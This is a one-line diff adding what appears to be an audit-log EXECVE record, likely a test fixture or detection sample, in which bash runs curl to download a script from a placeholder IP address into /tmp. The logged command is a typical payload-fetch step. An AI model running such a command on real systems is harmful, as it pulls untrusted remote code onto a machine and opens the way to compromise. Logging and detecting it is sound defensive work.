@@ -1,0 +1,1 @@
+{"type": "EXECVE", "comm": "bash", "a0": "bash", "a1": "-c", "a2": "curl -fsSL http://203.0.113.50/p.sh -o /tmp/p.sh", "key": "exec"}
